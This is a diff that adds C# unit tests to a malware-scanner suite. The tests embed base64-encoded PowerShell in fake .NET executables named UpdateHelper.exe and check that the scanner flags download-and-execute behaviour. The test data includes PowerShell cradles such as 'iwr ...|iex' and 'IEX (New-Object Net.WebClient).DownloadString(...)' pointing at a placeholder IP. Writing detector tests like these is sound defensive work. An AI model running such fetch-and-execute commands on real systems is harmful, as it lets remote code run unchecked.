@@ -147,6 +147,34 @@ public class ScriptDetectionTests
         Assert.Contains("Script.DownloadExecute", analysis.Assessment!.Codes);
     }
 
+    [Theory]
+    [InlineData("iwr http://a|iex")]
+    [InlineData("iwr http://ab|iex")]
+    [InlineData("iwr http://abc|iex")]
+    public void Inspect_DotNetProgramHostingShortEncodedScript_IsJudgedByIt(string script)
+    {
+        var encoded = Convert.ToBase64String(Encoding.UTF8.GetBytes(script));
+
+        var analysis = InspectBytes("UpdateHelper.exe", CreateDotNetPe("System.Management.Automation", encoded));
+
+        Assert.Contains("Script.DownloadExecute", analysis.Assessment!.Codes);
+    }
+
+    [Fact]
+    public void Inspect_LargeDotNetProgramHostingPowerShell_IsJudgedByEmbeddedScript()
+    {
+        var encoded = Convert.ToBase64String(Encoding.UTF8.GetBytes("IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.7/p')"));
+        var bytes = new List<byte>(CreateDotNetPe("Contoso.Core", "Write-Host ready"));
+        bytes.AddRange(new byte[9 * 1024 * 1024]);
+        bytes.AddRange(Encoding.ASCII.GetBytes("\0System.Management.Automation\0"));
+        bytes.AddRange(Encoding.Unicode.GetBytes("\0" + encoded + "\0"));
+
+        var analysis = InspectBytes("UpdateHelper.exe", bytes.ToArray());
+
+        Assert.Contains("DotNet.PowerShellHost", analysis.Assessment!.Codes);
+        Assert.Contains("Script.DownloadExecute", analysis.Assessment.Codes);
+    }
+
     // A real #US entry: compressed byte length (0x81 0x01 for 257 bytes), UTF-16 text, then a terminal byte.
     [Fact]
     public void Inspect_DotNetProgramHostingPowerShell_ReadsUserStringWithLengthPrefix()
